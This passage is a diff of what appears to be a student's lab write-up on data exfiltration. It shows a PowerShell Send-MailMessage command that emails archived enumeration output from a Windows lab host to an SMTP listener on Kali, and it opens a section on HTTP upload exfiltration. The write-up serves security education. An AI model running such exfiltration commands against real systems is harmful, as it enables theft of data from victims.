@@ -332,7 +332,9 @@ Makecab was the hardest I think the easiest was regular 7zip
 
 - Attackers can use this as a way to exfiltrate data that has already been collected. It can also be used as an initial access point to drop malware or create persistence.
 
+- Done on Kali 
 ```
+sudo apt update 
 sudo apt install python3-aiosmtpd -y
 ```
 
@@ -374,8 +376,13 @@ On Windows, send the attachments using Powershell's Send-MailMessage
 Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
 ---
-[Video](https://drive.google.com/file/d/1Ot4ss03479eeRJDwIJAKZ21vKR1G_k0D/view?usp=drive_link)
+### [Video](https://drive.google.com/file/d/1Ot4ss03479eeRJDwIJAKZ21vKR1G_k0D/view?usp=drive_link)
  
+---
+### HTTP 
 
+Attackers use POST requests, these are built in to send data from one place to another usually a client to a server.  
 
+- These are ways that we can exfiltrate across HTTP, I choose to work with upload server this is python based and uses windows PowerShell 
 
+First on Kali we need to download and run our upload server 
